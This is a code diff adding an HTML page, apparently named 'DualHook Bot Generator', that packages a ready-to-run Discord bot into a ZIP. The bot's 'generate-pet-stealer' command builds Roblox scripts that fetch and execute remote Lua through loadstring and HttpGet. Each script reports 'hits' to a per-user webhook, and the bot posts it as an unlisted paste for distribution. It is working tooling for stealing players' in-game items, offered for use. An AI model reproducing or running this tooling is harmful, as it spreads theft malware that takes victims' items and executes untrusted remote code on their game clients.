@@ -1,0 +1,250 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>DualHook Bot Generator</title>
+<style>
+    * { margin: 0; padding: 0; box-sizing: border-box; }
+    body {
+        font-family: 'Segoe UI', sans-serif;
+        background: linear-gradient(135deg, #0d1117, #161b22);
+        color: #e6e6e6;
+        display: flex;
+        justify-content: center;
+        align-items: center;
+        height: 100vh;
+        padding: 20px;
+    }
+    .container {
+        background: #161b22;
+        padding: 30px;
+        border-radius: 16px;
+        width: 95%;
+        max-width: 700px;
+        box-shadow: 0 10px 25px rgba(0,0,0,0.5);
+        display: flex;
+        flex-direction: column;
+        gap: 18px;
+    }
+    h1 { text-align: center; font-size: 2rem; color: #00e1ff; }
+    .subtitle { text-align: center; color: #9ea7b3; font-size: 1rem; margin-bottom: 10px; }
+    label { font-size: 0.95rem; margin-bottom: 6px; display: block; color: #c9d1d9; }
+    input {
+        width: 100%;
+        padding: 12px 14px;
+        border: 1px solid #30363d;
+        border-radius: 10px;
+        background: #0d1117;
+        color: #e6e6e6;
+        font-size: 0.95rem;
+        transition: 0.3s;
+    }
+    input:focus {
+        outline: none;
+        border-color: #00e1ff;
+        box-shadow: 0 0 8px rgba(0,225,255,0.4);
+    }
+    .btn {
+        padding: 12px;
+        font-weight: 600;
+        border: none;
+        border-radius: 10px;
+        font-size: 1rem;
+        cursor: pointer;
+        transition: 0.3s;
+        width: 100%;
+    }
+    .btn-generate {
+        background: #00e1ff;
+        color: #0d1117;
+    }
+    .btn-generate:hover {
+        background: #00bfe0;
+    }
+    .credits {
+        text-align: center;
+        font-size: 13px;
+        color: #8b949e;
+        margin-top: 10px;
+    }
+    .credits a { color: #00e1ff; text-decoration: none; font-weight: bold; }
+    .credits a:hover { text-decoration: underline; }
+    /* Toast Notification */
+    .toast {
+        position: fixed;
+        bottom: 20px;
+        right: 20px;
+        background: #21262d;
+        color: #fff;
+        padding: 12px 20px;
+        border-radius: 8px;
+        font-size: 14px;
+        box-shadow: 0 4px 12px rgba(0,0,0,0.4);
+        opacity: 0;
+        transform: translateY(20px);
+        transition: all 0.4s ease;
+        z-index: 1000;
+    }
+    .toast.show {
+        opacity: 1;
+        transform: translateY(0);
+    }
+</style>
+</head>
+<body>
+<div class="container">
+    <h1>DualHook Bot Generator</h1>
+    <p class="subtitle">Fill in details to download your bot setup ZIP.</p>
+
+    <label>Discord Bot Token</label>
+    <input type="text" id="botToken" placeholder="Enter your bot token">
+
+    <label>Pastefy API Key</label>
+    <input type="text" id="pastefyKey" placeholder="Enter your Pastefy API key">
+
+    <label>Script URL</label>
+    <input type="text" id="scriptUrl" placeholder="Enter your script URL">
+
+    <label>Generator Channel ID</label>
+    <input type="text" id="channelId" placeholder="Enter the command channel ID">
+
+    <button class="btn btn-generate" onclick="generateZip()">Generate & Download ZIP</button>
+    <p class="credits">Made by <a href="#">Scripts.SM</a></p>
+</div>
+
+<div id="toast" class="toast"></div>
+
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js"></script>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/FileSaver.js/2.0.5/FileSaver.min.js"></script>
+
+<script>
+function showToast(message) {
+    const toast = document.getElementById('toast');
+    toast.textContent = message;
+    toast.classList.add('show');
+    setTimeout(() => toast.classList.remove('show'), 2500);
+}
+
+function generateZip() {
+    const botToken = document.getElementById('botToken').value.trim();
+    const pastefyKey = document.getElementById('pastefyKey').value.trim();
+    const scriptUrl = document.getElementById('scriptUrl').value.trim();
+    const channelId = document.getElementById('channelId').value.trim();
+
+    if(!botToken || !pastefyKey || !scriptUrl || !channelId) {
+        alert("Please fill all fields!");
+        return;
+    }
+
+    const mainPy = `
+import discord
+from discord import app_commands
+from discord.ext import commands
+import requests
+
+TOKEN = "${botToken}"
+PASTEFY_API_KEY = "${pastefyKey}"
+COMMAND_CHANNEL_ID = ${channelId}
+ADMIN_ROLE_NAME = "Admin"
+
+intents = discord.Intents.default()
+intents.guilds = True
+intents.members = True
+client = commands.Bot(command_prefix="!", intents=intents)
+tree = client.tree
+
+@client.event
+async def on_ready():
+    print(f"✅ Logged in as {client.user} ({client.user.id})")
+    try:
+        synced = await tree.sync()
+        print(f"✅ Synced {len(synced)} command(s).")
+    except Exception as e:
+        print(f"❌ Error syncing commands: {e}")
+
+@tree.command(name="generate-pet-stealer", description="Create your own pet stealer script.")
+@app_commands.describe(username="Roblox username (required)", webhook="Custom webhook (optional)", lua="Additional Lua code (optional)")
+async def generate_pet_stealer(interaction: discord.Interaction, username: str, webhook: str = None, lua: str = None):
+    if interaction.channel_id != COMMAND_CHANNEL_ID:
+        await interaction.response.send_message(f"❌ Use this command in: https://discord.com/channels/{interaction.guild_id}/{COMMAND_CHANNEL_ID}", ephemeral=True)
+        return
+    await interaction.response.send_message("✅ Please check your DMs.", ephemeral=True)
+    guild = interaction.guild
+    member = interaction.user
+    extra_code = f"\\n{lua.strip()}" if lua else ""
+
+    old_embed = discord.Embed(title="📦 Script is Ready!", color=0x00bfff)
+
+    if webhook:
+        final_script = f"""getgenv().Webhook = "{webhook}"
+getgenv().Username = "{username}"
+loadstring(game:HttpGet("${scriptUrl}"))(){extra_code}"""
+        channel_link = None
+    else:
+        category = None
+        for cat in guild.categories:
+            if cat.name.startswith("USERS") and len(cat.channels) < 50:
+                category = cat
+                break
+        if category is None:
+            num = sum(1 for c in guild.categories if c.name.startswith("USERS")) + 1
+            category = await guild.create_category(f"USERS{'' if num == 1 else num}")
+            for role in guild.roles:
+                if role.name == ADMIN_ROLE_NAME:
+                    await category.set_permissions(role, view_channel=True)
+            await category.set_permissions(guild.default_role, view_channel=False)
+        safe_name = member.name.lower().replace(" ", "-")
+        channel = await guild.create_text_channel(name=safe_name, category=category)
+        await channel.set_permissions(member, view_channel=True)
+        await channel.send("✅ You will receive your hits here!")
+        wh = await channel.create_webhook(name=f"{member.name}-webhook")
+        auto_webhook_url = wh.url
+        channel_link = f"<#{channel.id}>"
+        final_script = f"""getgenv().Webhook = "{auto_webhook_url}"
+getgenv().Username = "{username}"
+loadstring(game:HttpGet("${scriptUrl}"))(){extra_code}"""
+
+    headers = {"Authorization": f"Bearer {PASTEFY_API_KEY}", "Content-Type": "application/json", "Accept": "application/json"}
+    data = {"type": "PASTE", "title": "GAG.lua", "content": final_script, "visibility": "UNLISTED", "encrypted": False}
+    response = requests.post("https://pastefy.app/api/v2/paste", json=data, headers=headers)
+    if response.status_code != 200:
+        await member.send("❌ Failed to upload to Pastefy.")
+        return
+
+    raw_url = response.json()['paste']['raw_url']
+    loadstring_code = f"loadstring(game:HttpGet(\\"{raw_url}\\", true))()"
+    old_embed.add_field(name="Pets Stealer Script:", value=f"\\n\\n\\\`\\\`\\\`lua\\n{loadstring_code}\\n\\\`\\\`\\\`", inline=False)
+
+    class StealerView(discord.ui.View):
+        def __init__(self): super().__init__(timeout=None)
+        @discord.ui.button(label="Copy Stealer", style=discord.ButtonStyle.primary)
+        async def copy_button(self, interaction_button: discord.Interaction, button: discord.ui.Button):
+            await interaction_button.response.send_message(f"{loadstring_code}", ephemeral=True)
+
+    await member.send(embed=old_embed, view=StealerView())
+    if not webhook and channel_link:
+        new_embed = discord.Embed(description=f"🔄 You will receive hits in:\\n{channel_link}", color=0x00bfff)
+        await member.send(embed=new_embed)
+
+client.run(TOKEN)
+`;
+
+    const discloudConfig = `TYPE=python\nMAIN=main.py`;
+    const requirements = `discord.py\nrequests\npython-dotenv`;
+    const packageJson = `{\n  "name": "discord-pet-bot",\n  "main": "main.py",\n  "type": "python"\n}`;
+
+    const zip = new JSZip();
+    zip.file("main.py", mainPy);
+    zip.file("discloud.config", discloudConfig);
+    zip.file("requirements.txt", requirements);
+    zip.file("package.json", packageJson);
+
+    zip.generateAsync({ type: "blob" }).then(content => {
+        saveAs(content, "DualHook-Bot.zip");
+        showToast("✅ ZIP generated successfully!");
+    });
+}
+</script>
+</body>
+</html>
